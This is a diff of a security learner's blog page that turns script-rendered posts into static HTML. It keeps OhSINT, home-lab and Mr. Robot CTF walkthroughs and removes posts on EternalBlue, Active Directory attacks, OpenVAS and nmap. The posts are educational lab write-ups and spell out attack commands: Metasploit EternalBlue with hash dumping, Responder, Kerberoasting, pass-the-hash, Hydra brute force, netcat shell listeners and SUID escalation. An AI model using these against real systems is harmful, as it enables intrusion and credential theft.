@@ -5,34 +5,28 @@
   <meta name="viewport" content="width=device-width, initial-scale=1.0">
   <title>Blog / Writeups - Brandon Sweat</title>
   <link rel="stylesheet" href="assets/css/editorial.css">
+  <style>
+    .post-list .article-body + .article-body { border-top: 1px solid var(--line); }
+    .post-list .prose h3 { font-size: 28px; line-height: 1.2; letter-spacing: -.03em; font-weight: 500; margin: 34px 0 14px; }
+    .post-list .prose h4 { margin: 20px 0 10px; }
+  </style>
 </head>
 <body>
 <header class="masthead" data-masthead></header>
 <main class="page" id="main">
 
-  <section class="post-list" id="post-list"></section>
-</main>
-<div class="article-overlay" id="article-overlay" role="dialog" aria-modal="true" aria-labelledby="article-title" tabindex="-1">
-  <nav class="article-nav"><button class="article-back" onclick="closeArticle()">Back to posts</button><span class="article-date-nav count" id="article-date-nav"></span></nav>
-  <article class="article-body"><p class="article-kicker" id="article-kicker"></p><h1 class="article-title" id="article-title"></h1><div class="prose" id="article-prose"></div></article>
-</div>
-<footer class="site-footer" data-footer></footer>
-<script src="assets/js/editorial.js"></script>
-<script>
-const posts = [
-    {
-      id: 7,
-      date: 'Apr 2026',
-      title: 'TryHackMe: OhSINT - Open-Source Intelligence Walkthrough',
-      excerpt: 'A Windows XP wallpaper with hidden EXIF data kicks off a chain of OSINT discoveries across Twitter, GitHub, Wigle.net, and WordPress. Also I got the flag and then typo\'d it. Heartbreaking.',
-      kicker: '// TryHackMe / OSINT Writeup',
-      body: `
+  <h1 class="sr-only">Journal</h1>
+  <section class="post-list" aria-label="Journal posts">
+    <article class="article-body" id="post-7" aria-labelledby="post-title-7">
+      <p class="article-kicker">// TryHackMe / OSINT Writeup · Apr 2026</p>
+      <h2 class="article-title" id="post-title-7">TryHackMe: OhSINT - Open-Source Intelligence Walkthrough</h2>
+      <div class="prose">
         <div class="note"><strong>// Spoiler Warning:</strong> This writeup covers the full solution to TryHackMe's OhSINT room, including anything connected to the GitHub <em>OWoodfl1nt</em> and Twitter <em>@OWoodflint</em>. Stop here if you want to try it yourself first. Also let the record show I finished this room correctly the first time and then typo'd the final flag. Heartbreaking.</div>
 
-        <h2>Overview</h2>
+        <h3>Overview</h3>
         <p>OhSINT is TryHackMe's introductory OSINT room. You're given a single image file - a screenshot of the Windows XP default desktop - and tasked with extracting seven pieces of information about a person using only open-source intelligence techniques. No exploitation, no brute force. Just Google, some metadata tools, and a willingness to click around.</p>
 
-        <h2>Step 1 - Pull the EXIF Metadata</h2>
+        <h3>Step 1 - Pull the EXIF Metadata</h3>
         <p>The image itself looks completely boring. That's the point. The real content is in the metadata baked into the file. Running it through <em>exif.tools</em> (or <code>exiftool</code> on the command line) reveals a useful payload:</p>
         <pre>exiftool WindowsXP.jpg</pre>
         <p>Key fields that came back:</p>
@@ -43,22 +37,22 @@ const posts = [
         </ul>
         <p>The coordinates initially looked promising. They came back in a non-standard format, which seemed to point toward a major city. I tried the obvious answers - the city itself, then a specific neighborhood - both missed. Reformatting the coordinates pointed me somewhere else entirely, and the nearest big city to those coordinates also missed. Lesson: don't anchor too hard on coordinates when other leads are available. Move on.</p>
 
-        <h2>Step 2 - Google the Copyright Holder</h2>
+        <h3>Step 2 - Google the Copyright Holder</h3>
         <p>The copyright field said <em>OWoodflint</em>. That's not a common name. Dropping it into Google surfaced three results at the top of the first page: a Twitter account, a WordPress site, and a GitHub profile. Hitting the top of the SEO like that is a dead giveaway in a CTF - open all three.</p>
 
-        <h2>Step 3 - Twitter -> BSSID</h2>
+        <h3>Step 3 - Twitter -> BSSID</h3>
         <p>The Twitter account had a tweet containing a <em>BSSID</em> (a hardware identifier for a specific wireless access point). Easy flag. One down.</p>
 
-        <h2>Step 4 - Wigle.net -> City + SSID</h2>
+        <h3>Step 4 - Wigle.net -> City + SSID</h3>
         <p>With the BSSID in hand, I plugged it into <em>Wigle.net</em> - a crowd-sourced database that maps wireless networks across the world. Wigle had that BSSID on file, pinned to a network in <em>London</em>, and returned the SSID of the access point as well. Two more flags knocked out in one lookup.</p>
 
-        <h2>Step 5 - GitHub -> Email Address</h2>
+        <h3>Step 5 - GitHub -> Email Address</h3>
         <p>The GitHub profile had an About Me section with his <em>email address</em> sitting right there in plain text. Flag.</p>
 
-        <h2>Step 6 - WordPress -> Vacation City</h2>
+        <h3>Step 6 - WordPress -> Vacation City</h3>
         <p>His WordPress page mentioned the city he was currently on vacation in. Another flag, right on the surface.</p>
 
-        <h2>Step 7 - The Password (The Hard One)</h2>
+        <h3>Step 7 - The Password (The Hard One)</h3>
         <p>Finding the password was the only part that actually required digging. My first instinct was to look for exploitable vulnerabilities in WordPress - which, fair, there are plenty - but that felt like the wrong layer for a beginner OSINT room. I pulled back and started closer to the surface.</p>
         <ul>
           <li>Checked the GitHub commit history for the page - looking for anything posted in plaintext and then deleted. Nothing useful.</li>
@@ -70,7 +64,7 @@ const posts = [
         <p>Copied the full string, pasted it as the flag. It hit. What a silly problem.</p>
         <p>And then I typo'd it on submission. The room still counts it as a solve but the personal record shows a red mark that will haunt me.</p>
 
-        <h2>Key Takeaways</h2>
+        <h3>Key Takeaways</h3>
         <ul>
           <li>EXIF metadata is real and routinely overlooked. Strip it from anything you publish publicly if you care about location privacy.</li>
           <li>A unique username across multiple platforms is an OSINT goldmine - one search and you've mapped someone's entire internet presence.</li>
@@ -78,137 +72,28 @@ const posts = [
           <li>Hidden text in page source (white-on-white, zero-opacity, off-screen) is a real technique for both CTF flag hiding and malicious content obfuscation. Always worth checking the source when you're stuck.</li>
           <li>Don't start at the exploit layer. The answer is almost always in the content first.</li>
         </ul>
-      `
-    },
-    {
-      id: 6,
-      date: 'Apr 2026',
-      title: 'OpenVAS on Metasploitable - My First Vulnerability Scan',
-      excerpt: 'Standing up OpenVAS by Greenbone in a VirtualBox lab, running a full scan against Metasploitable, and digging into CVE-2011-3556 - an RCE in Java RMI that takes five commands to exploit.',
-      kicker: '// Vulnerability Scanning / HomeLab',
-      body: `
-        <h2>Overview</h2>
-        <p>I wanted hands-on experience with a real vulnerability scanner rather than just reading about them, and <em>OpenVAS by Greenbone</em> kept coming up as the go-to open-source option. So I set up a small VirtualBox lab, pointed it at a deliberately broken target, and let it rip. Here's what I found - and what I learned.</p>
-
-        <h2>Lab Setup</h2>
-        <p>The environment was straightforward: two VMs on an isolated virtual network inside VirtualBox.</p>
-        <ul>
-          <li><em>Kali Linux</em> - attacker machine, running OpenVAS (Greenbone Community Edition)</li>
-          <li><em>Metasploitable 2</em> - the intentionally vulnerable target</li>
-        </ul>
-        <p>After getting both machines updated and able to reach each other, I confirmed connectivity with a quick ping and moved on to recon.</p>
-
-        <h2>Reconnaissance</h2>
-        <p>Nmapping Metasploitable is always humbling - it returns a wall of open ports that would give any sysadmin a headache:</p>
-        <pre>nmap -sV -sC --open &lt;TARGET_IP&gt;</pre>
-        <p>The output confirmed the target was alive, listening on dozens of ports, and very much vulnerable. With a solid picture of the attack surface, it was time to hand things off to the scanner.</p>
-
-        <h2>Running the Scan</h2>
-        <p>In the OpenVAS web UI (accessible at <em>https://localhost:9392</em>), I created a new task targeting Metasploitable's IP and selected the <em>Full and Fast</em> scan configuration - the broadest standard option, which tests all ports and runs the full NVT plugin library against the findings.</p>
-        <p>The scan ran for about <em>15 minutes</em>, methodically working through every open port. The full report is linked below.</p>
-        <p><a href="documents/metasploitableReport.pdf" target="_blank">-> View the OpenVAS scan report (PDF)</a></p>
-
-        <h2>Results: 23 High-Severity Findings</h2>
-        <p>The idea of having to remediate a network this bad is genuinely overwhelming. OpenVAS surfaced <em>23 "High" severity vulnerabilities</em>, plus a longer tail of mediums and lows. The good news: roughly half of the criticals have straightforward fixes.</p>
-        <ul>
-          <li>Outdated services with known CVEs -> <em>update from vendor</em></li>
-          <li>Default credentials still active (admin:admin, postgres:postgres) -> <em>change immediately</em></li>
-          <li>Unnecessary services exposed -> <em>disable or replace with a safer alternative</em></li>
-        </ul>
-        <p>Many of these are easy to verify after remediation - patch a service, confirm the old credentials fail, mark it closed. The screaming red flags are often the easiest to eliminate once you know what you're looking for.</p>
-
-        <h2>Deep Dive: CVE-2011-3556 - Java RMI RCE</h2>
-        <p>One finding stood out: <em>CVE-2011-3556</em>, a weakness in Java's Remote Method Invocation (RMI) registry. This one earns its severity - it allows an attacker to achieve <em>remote code execution via server-side request forgery</em> by deserializing a crafted payload against the RMI registry.</p>
-        <p>The attack chain is almost offensively simple:</p>
-        <pre># 1. Deserialize the RMI registry with a crafted payload (e.g. AnTrinh's)
-# 2. Open a listener for the incoming RMI connection
-nc -lvnp 4444
-# 3. Open a listener for the reverse shell
-nc -lvnp 4445
-# 4. Send the payload to the remote RMI service
-# 5. Catch the shell</pre>
-        <p>Five commands. Remote code execution on a fairly common, often-misconfigured service with millions of Java deployments in the wild.</p>
-        <p>What makes this particularly frustrating from a remediation standpoint is that <em>a simple update isn't enough</em>. The fix requires a redeployment of the service with class-loading disabled - not just a patch. That's a meaningful operational cost, which is probably why this vulnerability lingered so long.</p>
-        <div class="note"><strong>// Credit:</strong> Thanks to <a href="https://blog.tneitzel.eu/" target="_blank">Tobias Neitzel</a> for the detailed writeup on CVE-2011-3556 that made this exploitation chain click.</div>
-
-        <h2>Takeaways</h2>
-        <ul>
-          <li>OpenVAS is genuinely powerful for a free tool - the NVT coverage is broad and the HTML/PDF reports are clear enough to act on directly.</li>
-          <li>Default credentials and unpatched services remain the low-hanging fruit in almost every environment. They showed up here constantly.</li>
-          <li>Not every "High" severity finding has the same remediation complexity. Triage by fix effort, not just severity score.</li>
-          <li>CVE-2011-3556 is a good reminder that some vulnerabilities require architectural fixes, not just patches - and those are the ones that tend to stay open longest.</li>
-        </ul>
-      `
-    },
-    {
-      id: 0,
-      date: 'Apr 2025',
-      title: 'TryHackMe: Blue - EternalBlue Exploitation Walkthrough',
-      excerpt: 'Step-by-step exploitation of MS17-010 using Metasploit, followed by post-exploitation enumeration and privilege escalation on Windows 7.',
-      kicker: '// TryHackMe / CTF Writeup',
-      body: `
-        <h2>Overview</h2>
-        <p>Blue is a beginner-level TryHackMe room that walks you through exploiting <em>MS17-010 (EternalBlue)</em> - the vulnerability behind the WannaCry ransomware outbreak. The target is a Windows 7 machine with SMB exposed. This writeup covers recon, exploitation, and post-exploitation from start to finish.</p>
-
-        <h2>Reconnaissance</h2>
-        <p>Start with an nmap scan to identify open ports and services:</p>
-        <pre>nmap -sV -sC -p- --min-rate 5000 &lt;TARGET_IP&gt;</pre>
-        <p>Key findings: ports 135, 139, and 445 open (SMB), Windows 7 identified. Run the vuln script to confirm MS17-010:</p>
-        <pre>nmap --script smb-vuln-ms17-010 -p 445 &lt;TARGET_IP&gt;</pre>
-        <p>Output should show <em>VULNERABLE: Remote Code Execution vulnerability in Microsoft SMBv1</em>. That's our entry point.</p>
-
-        <h2>Exploitation</h2>
-        <p>Fire up Metasploit and load the EternalBlue module:</p>
-        <pre>msfconsole
-use exploit/windows/smb/ms17_010_eternalblue
-set RHOSTS &lt;TARGET_IP&gt;
-set LHOST &lt;YOUR_IP&gt;
-run</pre>
-        <p>If the shell drops, background it with <em>Ctrl+Z</em> and upgrade to Meterpreter:</p>
-        <pre>use post/multi/manage/shell_to_meterpreter
-set SESSION 1
-run</pre>
-
-        <h2>Post-Exploitation</h2>
-        <p>With a Meterpreter session open, check your privilege level - you should already be SYSTEM:</p>
-        <pre>getuid
-# Server username: NT AUTHORITY\SYSTEM</pre>
-        <p>Dump password hashes from the SAM database:</p>
-        <pre>hashdump</pre>
-        <p>Crack the hashes offline with John or pass them directly. The room flags are hidden in common locations - check user desktops and the root of C:\\.</p>
-
-        <h2>Key Takeaways</h2>
-        <ul>
-          <li>SMBv1 should be disabled on every Windows machine in your environment - no exceptions.</li>
-          <li>MS17-010 is still found in the wild on unpatched legacy systems. It's a critical patch to verify in any audit.</li>
-          <li>EternalBlue gives you SYSTEM immediately - no privilege escalation step needed, which is what makes it so dangerous.</li>
-        </ul>
-        <div class="note"><strong>// Note:</strong> This walkthrough is for educational purposes on a controlled lab environment. Never run these tools against systems you don't own or have explicit written permission to test.</div>
-      `
-    },
-    {
-      id: 1,
-      date: 'Mar 2025',
-      title: 'Building a Home Security Lab on a Budget',
-      excerpt: 'How I set up a functional pentesting lab using Proxmox, pfSense, and vulnerable VMs - total cost under $200.',
-      kicker: '// Lab Setup / HomeLab',
-      body: `
-        <h2>Why Build a Home Lab?</h2>
+      </div>
+    </article>
+    <article class="article-body" id="post-1" aria-labelledby="post-title-1">
+      <p class="article-kicker">// Lab Setup / HomeLab · Mar 2025</p>
+      <h2 class="article-title" id="post-title-1">Building a Home Security Lab on a Budget</h2>
+      <div class="prose">
+        <h3>Why Build a Home Lab?</h3>
         <p>Practicing on TryHackMe and HackTheBox is great, but having your own lab lets you break things, rebuild them, and get hands-on with real enterprise configurations - Active Directory, network segmentation, firewall rules - without paying for cloud time or worrying about scope.</p>
         <p>Total hardware cost for my setup: <em>under $200</em>, built around a used mini PC from eBay.</p>
 
-        <h2>Hardware</h2>
+        <h3>Hardware</h3>
         <ul>
           <li><em>Mini PC (Beelink / HP EliteDesk)</em> - 16GB RAM, 256GB SSD. Used on eBay for ~$120. This runs Proxmox as the hypervisor.</li>
           <li><em>Network switch</em> - cheap unmanaged 5-port switch for VLAN testing (~$15).</li>
           <li>Your existing router is fine for now. pfSense will handle internal segmentation.</li>
         </ul>
 
-        <h2>Proxmox Setup</h2>
+        <h3>Proxmox Setup</h3>
         <p>Proxmox is a free, open-source hypervisor that runs on bare metal. Download the ISO from proxmox.com and flash it to a USB drive with Balena Etcher. Boot from USB and follow the installer - it's straightforward.</p>
         <p>Once installed, access the web UI at <em>https://&lt;proxmox-ip&gt;:8006</em> from another machine on your network.</p>
 
-        <h2>Network Architecture</h2>
+        <h3>Network Architecture</h3>
         <p>The goal is isolated segments so your attack machine can't accidentally reach your real network:</p>
         <ul>
           <li><em>vmbr0</em> - bridged to your physical NIC, internet-facing</li>
@@ -223,7 +108,7 @@ iface vmbr1 inet static
     bridge-stp off
     bridge-fd 0</pre>
 
-        <h2>VMs Running in My Lab</h2>
+        <h3>VMs Running in My Lab</h3>
         <ul>
           <li><em>Kali Linux</em> - primary attack machine</li>
           <li><em>Windows Server 2019</em> - Active Directory domain controller</li>
@@ -232,7 +117,7 @@ iface vmbr1 inet static
           <li><em>pfSense</em> - firewall, DHCP, DNS for the lab segment</li>
         </ul>
 
-        <h2>What I Practice In It</h2>
+        <h3>What I Practice In It</h3>
         <ul>
           <li>AD attack chains: LLMNR poisoning, Kerberoasting, Pass-the-Hash</li>
           <li>Network scanning and service enumeration</li>
@@ -240,65 +125,21 @@ iface vmbr1 inet static
           <li>Firewall rule testing and network traffic analysis with Wireshark</li>
         </ul>
         <div class="note"><strong>// Tip:</strong> Take Proxmox snapshots before and after major changes. Being able to roll back in seconds is one of the biggest advantages of a virtualized lab.</div>
-      `
-    },
-    {
-      id: 2,
-      date: 'Feb 2025',
-      title: 'Active Directory 101: Attacks and Defenses for Beginners',
-      excerpt: 'Common AD misconfigurations - Kerberoasting, Pass-the-Hash, LLMNR poisoning - explained from an offensive and defensive lens.',
-      kicker: '// Security Concepts / Active Directory',
-      body: `
-        <h2>Why Active Directory Matters</h2>
-        <p>Active Directory is the identity backbone of most corporate Windows environments. It manages users, computers, groups, and policies across an organization. From an attacker's perspective, <em>compromising AD means compromising everything</em>. Understanding how it gets abused is essential whether you're on offense or defense.</p>
-
-        <h2>LLMNR Poisoning</h2>
-        <p>LLMNR (Link-Local Multicast Name Resolution) is a protocol Windows uses when DNS fails. If a machine tries to resolve a hostname that doesn't exist, it broadcasts a request to the entire network. An attacker listening on the network can respond first, capturing the victim's <em>NTLMv2 hash</em>.</p>
-        <p>Tool: <em>Responder</em></p>
-        <pre>sudo python3 Responder.py -I eth0 -wv</pre>
-        <p>Crack the captured hash offline with Hashcat:</p>
-        <pre>hashcat -m 5600 captured.txt /usr/share/wordlists/rockyou.txt</pre>
-        <p><em>Defense:</em> Disable LLMNR and NBT-NS via Group Policy. If you don't use them, there's no reason to leave them on.</p>
-
-        <h2>Kerberoasting</h2>
-        <p>Any authenticated domain user can request a Kerberos service ticket for any Service Principal Name (SPN). That ticket is encrypted with the service account's password hash - which means you can take it offline and crack it.</p>
-        <pre># Request all SPNs with Impacket
-GetUserSPNs.py domain/user:password -dc-ip &lt;DC_IP&gt; -request</pre>
-        <p>Then crack with Hashcat (-m 13100 for Kerberoast hashes).</p>
-        <p><em>Defense:</em> Use strong, random passwords (25+ chars) on service accounts. Audit SPNs regularly - any account with one is a target.</p>
-
-        <h2>Pass-the-Hash</h2>
-        <p>Windows often stores NTLM hashes in memory. If you've compromised one machine and dumped hashes, you can use those hashes directly to authenticate to other machines - <em>no password cracking needed</em>.</p>
-        <pre># With CrackMapExec
-crackmapexec smb &lt;TARGET_IP&gt; -u Administrator -H &lt;NTLM_HASH&gt;</pre>
-        <p><em>Defense:</em> Enable Protected Users security group for privileged accounts. Implement Credential Guard on Windows 10+ endpoints to prevent LSASS memory dumps.</p>
-
-        <h2>Quick Reference: Tools for AD Attacks</h2>
-        <ul>
-          <li><em>BloodHound</em> - maps AD relationships and finds attack paths to Domain Admin</li>
-          <li><em>Impacket</em> - Python toolkit for SMB, Kerberos, and LDAP attacks</li>
-          <li><em>CrackMapExec</em> - Swiss army knife for network-wide SMB/AD enumeration</li>
-          <li><em>Mimikatz</em> - credential dumping from Windows memory (LSASS)</li>
-          <li><em>Responder</em> - LLMNR/NBT-NS poisoning and hash capture</li>
-        </ul>
-      `
-    },
-    {
-      id: 3,
-      date: 'Jan 2025',
-      title: 'TryHackMe: Mr. Robot CTF - Full Walkthrough',
-      excerpt: 'All three flags via web enumeration, Hydra brute force, and GTFObins privilege escalation through nmap SUID.',
-      kicker: '// TryHackMe / CTF Writeup',
-      body: `
-        <h2>Overview</h2>
+      </div>
+    </article>
+    <article class="article-body" id="post-3" aria-labelledby="post-title-3">
+      <p class="article-kicker">// TryHackMe / CTF Writeup · Jan 2025</p>
+      <h2 class="article-title" id="post-title-3">TryHackMe: Mr. Robot CTF - Full Walkthrough</h2>
+      <div class="prose">
+        <h3>Overview</h3>
         <p>Mr. Robot is a medium-difficulty TryHackMe room themed around the TV show. There are three flags hidden on the machine. It involves web enumeration, brute-forcing a WordPress login, and a classic SUID privilege escalation via nmap's interactive mode.</p>
 
-        <h2>Flag 1 - robots.txt</h2>
+        <h3>Flag 1 - robots.txt</h3>
         <p>Start with an nmap scan to find open ports (80 and 443 - web only). Browse to the site and check <em>robots.txt</em> right away - it's always worth checking:</p>
         <pre>http://&lt;TARGET_IP&gt;/robots.txt</pre>
         <p>You'll find two entries: the first flag file and a dictionary file called <em>fsocity.dic</em>. Download both. Flag 1 is plaintext in the flag file.</p>
 
-        <h2>Flag 2 - WordPress Brute Force</h2>
+        <h3>Flag 2 - WordPress Brute Force</h3>
         <p>Gobuster reveals a WordPress install at /wp-login. The dictionary from robots.txt is our wordlist. First, find the username by trying the login form - WordPress helpfully tells you if a username is valid. The username is <em>elliot</em>.</p>
         <p>Sort and deduplicate the wordlist, then brute force with Hydra:</p>
         <pre>sort -u fsocity.dic > fsocity-clean.dic
@@ -308,7 +149,7 @@ hydra -l elliot -P fsocity-clean.dic &lt;TARGET_IP&gt; http-post-form \
         <pre>nc -lvnp 4444</pre>
         <p>Flag 2 is in /home/robot/ but owned by the robot user - it's readable once you pivot to that account. The robot user's password hash is in the same directory; crack it with John.</p>
 
-        <h2>Flag 3 - SUID Privilege Escalation</h2>
+        <h3>Flag 3 - SUID Privilege Escalation</h3>
         <p>Find SUID binaries on the system:</p>
         <pre>find / -perm -u=s -type f 2>/dev/null</pre>
         <p>nmap shows up - and an older version of nmap has an <em>interactive mode</em> that can spawn a shell:</p>
@@ -318,156 +159,17 @@ whoami
 # root</pre>
         <p>Flag 3 is in /root/. Game over.</p>
 
-        <h2>Key Takeaways</h2>
+        <h3>Key Takeaways</h3>
         <ul>
           <li>Always check robots.txt - CTF designers love hiding things in plain sight.</li>
           <li>WordPress is a common attack surface in real engagements. Brute-force protections are often misconfigured or absent.</li>
           <li>SUID misconfigurations are one of the most common Linux privilege escalation vectors. <em>GTFObins</em> is your reference for exploiting them.</li>
         </ul>
-      `
-    },
-    {
-      id: 4,
-      date: 'Dec 2024',
-      title: 'Nmap Cheat Sheet: The Scans I Actually Use',
-      excerpt: 'Moving past -sV and -A - practical nmap flags, NSE scripts, and timing options for real engagements and CTFs.',
-      kicker: '// Tools & Reference / Nmap',
-      body: `
-        <h2>The Basics (That Everyone Knows)</h2>
-        <pre># Service version detection + default scripts
-nmap -sV -sC &lt;TARGET&gt;
-
-# Aggressive scan (OS detection, version, scripts, traceroute)
-nmap -A &lt;TARGET&gt;</pre>
-        <p>These are fine for learning but slow in practice. Here's what I actually reach for.</p>
-
-        <h2>My Go-To Initial Scan</h2>
-        <p>Fast full-port scan first, then detailed scan on what's open:</p>
-        <pre># Step 1 - find all open ports quickly
-nmap -p- --min-rate 5000 -T4 &lt;TARGET&gt; -oN ports.txt
-
-# Step 2 - detailed scan on discovered ports only
-nmap -sV -sC -p 22,80,443,8080 &lt;TARGET&gt; -oN detailed.txt</pre>
-        <p>Running -p- with --min-rate 5000 hits all 65535 ports fast. Then you do the slow, thorough scan only on ports that are actually open. Saves significant time.</p>
-
-        <h2>Useful Flags I Reach For Often</h2>
-        <ul>
-          <li><em>-sU</em> - UDP scan. Often skipped, but DNS (53), SNMP (161), and TFTP (69) only show up here.</li>
-          <li><em>-O</em> - OS detection. Requires root. Useful for identifying Windows vs Linux targets quickly.</li>
-          <li><em>-Pn</em> - skip host discovery (ping). Use when ICMP is blocked - common on CTF targets and hardened hosts.</li>
-          <li><em>-oA output</em> - save results in all formats (normal, XML, grepable) at once. Always do this.</li>
-          <li><em>--open</em> - only show open ports. Cuts clutter when scanning subnets.</li>
-        </ul>
-
-        <h2>NSE Scripts Worth Knowing</h2>
-        <pre># SMB vulnerability check (MS17-010, EternalBlue)
-nmap --script smb-vuln-ms17-010 -p 445 &lt;TARGET&gt;
-
-# Full SMB enumeration
-nmap --script smb-enum-shares,smb-enum-users -p 445 &lt;TARGET&gt;
-
-# HTTP enumeration
-nmap --script http-enum -p 80,443 &lt;TARGET&gt;
-
-# FTP anonymous login check
-nmap --script ftp-anon -p 21 &lt;TARGET&gt;
-
-# Run all vuln scripts (noisy but thorough)
-nmap --script vuln &lt;TARGET&gt;</pre>
-
-        <h2>Timing Templates</h2>
-        <ul>
-          <li><em>-T1 / -T2</em> - slow, stealthy. Useful for evading IDS in real engagements.</li>
-          <li><em>-T3</em> - default. Balanced speed and reliability.</li>
-          <li><em>-T4</em> - faster. Fine for CTFs and lab environments where stealth doesn't matter.</li>
-          <li><em>-T5</em> - insane speed. Can miss results on unreliable networks.</li>
-        </ul>
-
-        <h2>Subnet Scanning</h2>
-        <pre># Scan a /24 for live hosts (ping sweep)
-nmap -sn 192.168.1.0/24
-
-# Quick port scan across a subnet
-nmap -p 22,80,443,445 --open 192.168.1.0/24</pre>
-        <div class="note"><strong>// Reminder:</strong> Save your output every time with -oA. There's nothing worse than finding something interesting and not having the scan results to reference later.</div>
-      `
-    },
-    {
-      id: 5,
-      date: 'Nov 2024',
-      title: 'What I Learned Studying for CompTIA Security+',
-      excerpt: 'Resources, study strategies, and the things that actually showed up on the exam - plus what I\'d do differently.',
-      kicker: '// Certifications / Study Notes',
-      body: `
-        <h2>Background</h2>
-        <p>Security+ was my first formal cybersecurity certification. I came into it with a solid IT background from helpdesk work but limited formal security training. Here's an honest breakdown of what worked, what didn't, and what actually showed up on the exam.</p>
-
-        <h2>Resources I Used</h2>
-        <ul>
-          <li><em>Professor Messer's SY0-701 Course</em> - Free on YouTube. Thorough, well-organized, and kept up to date. This was my primary resource.</li>
-          <li><em>Jason Dion's Practice Exams (Udemy)</em> - The closest thing to the real exam format. Do these last when you're close to ready, not early - save them as a calibration tool.</li>
-          <li><em>CompTIA's CertMaster Learn</em> - Expensive and not worth it if you're budget-conscious. Professor Messer covers the same material better for free.</li>
-          <li><em>TryHackMe - Pre-Security & SOC Level 1 paths</em> - Not directly Security+ content, but hands-on practice made the concepts stick much better than flashcards.</li>
-        </ul>
-
-        <h2>Study Strategy</h2>
-        <p>I studied for about 6 weeks, roughly an hour a day with heavier sessions on weekends. My approach:</p>
-        <ul>
-          <li>Watch Professor Messer's videos for a domain, then immediately do 20-30 related practice questions.</li>
-          <li>Keep a running notes doc of anything I got wrong and why.</li>
-          <li>In the final two weeks, switch almost entirely to practice exams. Aim for 85%+ consistently before scheduling.</li>
-          <li>Don't just memorize answers - understand <em>why</em> an answer is correct. The exam loves scenario-based questions that require actual reasoning.</li>
-        </ul>
-
-        <h2>What Actually Showed Up</h2>
-        <ul>
-          <li><em>Cryptography</em> - More than expected. Know the difference between symmetric vs asymmetric, common algorithms (AES, RSA, SHA), and when to use each.</li>
-          <li><em>Network security concepts</em> - Firewalls, IDS/IPS, VPNs, segmentation. Know what each does and the differences between similar technologies.</li>
-          <li><em>Threat actors and attack types</em> - Social engineering, phishing variants, insider threats. These are scenario-heavy.</li>
-          <li><em>Incident response</em> - The IR lifecycle comes up a lot. Know the phases cold.</li>
-          <li><em>Cloud and identity concepts</em> - The SY0-701 version leans heavily into cloud. Zero Trust, IAM, MFA, SSO.</li>
-        </ul>
-
-        <h2>What I'd Do Differently</h2>
-        <ul>
-          <li>Start practice exams earlier - I waited too long and some of the early study time was inefficient.</li>
-          <li>Spend more time on cryptography. I underestimated how much it showed up.</li>
-          <li>Do more hands-on labs alongside the theory - concepts sink in much faster when you've actually done them.</li>
-        </ul>
-        <div class="note"><strong>// Bottom line:</strong> Professor Messer + Dion practice exams is the winning combination. Don't overthink the resources - consistency matters more than the perfect study material.</div>
-      `
-    }
-  ];
-function renderPosts() {
-  const list = document.getElementById('post-list');
-  list.innerHTML = posts.map(p => '<button type="button" class="post-card" onclick="openArticle(' + p.id + ')">' +
-    '<span class="post-date">' + p.date + '</span>' +
-    '<span><span class="post-title">' + p.title + '</span><span class="post-excerpt">' + p.excerpt + '</span></span>' +
-    '<span class="post-arrow">Open</span></button>').join('');
-}
-
-function openArticle(id) {
-  const p = posts.find(x => x.id === id);
-  document.getElementById('article-kicker').textContent = p.kicker;
-  document.getElementById('article-title').textContent = p.title;
-  document.getElementById('article-prose').innerHTML = p.body;
-  document.getElementById('article-date-nav').textContent = p.date;
-  document.getElementById('article-overlay').classList.add('open'); window.articleReturnFocus = document.activeElement; document.getElementById('article-overlay').scrollTop = 0; document.querySelector('.article-back').focus(); history.replaceState(null, '', '#post-' + id);
-  document.body.style.overflow = 'hidden';
-}
-function closeArticle() { document.getElementById('article-overlay').classList.remove('open'); document.body.style.overflow = ''; history.replaceState(null, '', location.pathname); window.articleReturnFocus?.focus(); }
-document.addEventListener('keydown', e => { if (e.key === 'Escape') closeArticle(); });
-renderPosts();
-if (/^#post-\d+$/.test(location.hash)) { const id=Number(location.hash.slice(6)); if(posts.some(p=>p.id===id)) openArticle(id); }
-</script>
+      </div>
+    </article>
+  </section>
+</main>
+<footer class="site-footer" data-footer></footer>
+<script src="assets/js/editorial.js"></script>
 </body>
 </html>
-
-
-
-
-
-
-
-
-
